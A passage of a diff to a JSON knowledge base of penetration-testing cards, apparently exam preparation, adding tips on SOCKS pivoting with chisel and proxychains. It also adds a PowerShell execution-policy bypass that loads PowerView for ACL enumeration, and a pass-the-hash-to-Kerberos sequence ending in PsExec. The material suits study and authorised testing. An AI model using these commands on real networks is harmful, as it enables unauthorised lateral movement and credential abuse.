+  "interpretation": "One mismatch accounts for most of the lost time here: chisel's reverse SOCKS listener comes up on 127.0.0.1:1080 by default, while the shipped /etc/proxychains4.conf points at 127.0.0.1:9050 for Tor. Read the port chisel prints and edit the config, or every connection will be refused with a perfectly working tunnel. A SOCKS proxy carries TCP only - no ICMP and no raw packets - so ping will never work through it and nmap must be run as -sT -Pn or it reports nonsense that looks like a result. Anything that opens raw sockets or resolves names itself behaves oddly through proxychains, so prefer IP addresses over hostnames. Choose the shape to match the need: a dynamic proxy for broad enumeration, a local forward when you want exactly one service and no proxychains at all, and sshuttle when you want something that behaves like routing. Everything through a proxy is slow, so scan short port lists rather than full ranges, and expect timeouts to be the dominant cost. If the tunnel is up and a targeted scan through it finds no additional hosts, that is a genuine result about the second subnet rather than a tunnel fault.\n\nTwo practical notes from the course. Through a SOCKS proxy nmap must be -sT -Pn, and lowering tcp_read_time_out and tcp_connect_time_out in /etc/proxychains4.conf is what makes those scans finish in reasonable time. On a Windows pivot, check ssh.exe -V before uploading anything: Windows has shipped an OpenSSH client since 1803, and it does -L and -D like any other.",
   "decision": [
    {
     "set": "done_find",
@@ -20699,6 +20823,10 @@
    }
   ],
   "alternatives": [
+   {
+    "cmd": "ssh -o ProxyCommand='ncat --proxy-type socks5 --proxy 127.0.0.1:1080 %h %p' '<USER>'@'<INTERNAL_IP>'",
+    "explanation": "SSH through a SOCKS proxy without proxychains - useful when proxychains mangles the session"
+   },
    {
     "cmd": "ssh -D 9050 user@$IP",
     "explanation": "Dynamic SOCKS proxy over SSH - the zero-install version when you already have SSH credentials on the pivot",
@@ -21141,7 +21269,13 @@
   "conditional": {
    "when": "findDelegation reports an account with constrained or unconstrained delegation AND you hold that account's password or hash — the flag alone is only an indicator"
   },
-  "scope": "domain"
+  "scope": "domain",
+  "alternatives": [
+   {
+    "cmd": "powershell -ep bypass -c \"Import-Module .\\PowerView.ps1; Get-ObjectAcl -Identity '<GROUP>' | ? {$_.ActiveDirectoryRights -eq 'GenericAll'} | select SecurityIdentifier,ActiveDirectoryRights\"",
+    "explanation": "ACL enumeration from the host. Convert-SidToName turns the SID column into names you recognise"
+   }
+  ]
  },
  {
   "id": "v3-ad-12",
@@ -21979,7 +22113,7 @@
    }
   ],
   "expected": "getTGT prints 'Saving ticket in user.ccache'. psexec or wmiexec with -k -no-pass authenticates with no credential prompt and returns a shell as the user.",
-  "interpretation": "The practical reason to do this on an exam is not stealth, it is that some things only work over Kerberos: constrained delegation, S4U, and hosts configured to refuse NTLM. If NTLM pass-the-hash already gets you where you want to be, this card is a detour. Kerberos is stricter than NTLM in three specific ways, and all three show up here. It authenticates to names, so psexec must be given the FQDN and that name must resolve to the right host — an IP produces a principal-unknown error no matter how good your ticket is. It is time-sensitive, so a clock more than five minutes from the DC yields KRB_AP_ERR_SKEW. And it depends on the environment variable: if KRB5CCNAME names a file that does not exist, the tools quietly fall back to password authentication and then fail because you passed -no-pass, which reads like a credential problem and is not. Note what the ticket is and is not. A TGT acts for that user everywhere the user has rights, so it is not an escalation on its own — a low-privileged user's TGT buys you a low-privileged shell. The ticket also carries the group memberships that existed when it was issued, so if you have just changed a group membership you need a fresh TGT for it to count. Tickets expire, typically after ten hours, so a chain that worked earlier in the day may need getTGT re-run rather than debugging.",
+  "interpretation": "The practical reason to do this on an exam is not stealth, it is that some things only work over Kerberos: constrained delegation, S4U, and hosts configured to refuse NTLM. If NTLM pass-the-hash already gets you where you want to be, this card is a detour. Kerberos is stricter than NTLM in three specific ways, and all three show up here. It authenticates to names, so psexec must be given the FQDN and that name must resolve to the right host — an IP produces a principal-unknown error no matter how good your ticket is. It is time-sensitive, so a clock more than five minutes from the DC yields KRB_AP_ERR_SKEW. And it depends on the environment variable: if KRB5CCNAME names a file that does not exist, the tools quietly fall back to password authentication and then fail because you passed -no-pass, which reads like a credential problem and is not. Note what the ticket is and is not. A TGT acts for that user everywhere the user has rights, so it is not an escalation on its own — a low-privileged user's TGT buys you a low-privileged shell. The ticket also carries the group memberships that existed when it was issued, so if you have just changed a group membership you need a fresh TGT for it to count. Tickets expire, typically after ten hours, so a chain that worked earlier in the day may need getTGT re-run rather than debugging.\n\nThe course sequence is sekurlsa::pth to spawn a process holding the hash, then a network action such as net use \\\\<HOST> to turn it into a Kerberos ticket, then klist to confirm the ticket exists, and only then PsExec by HOSTNAME. Skipping the middle step leaves you with a process that has no ticket, and using an IP at the end forces NTLM and wastes the ticket you just built.",
   "decision": [
    {
     "set": "done_find",
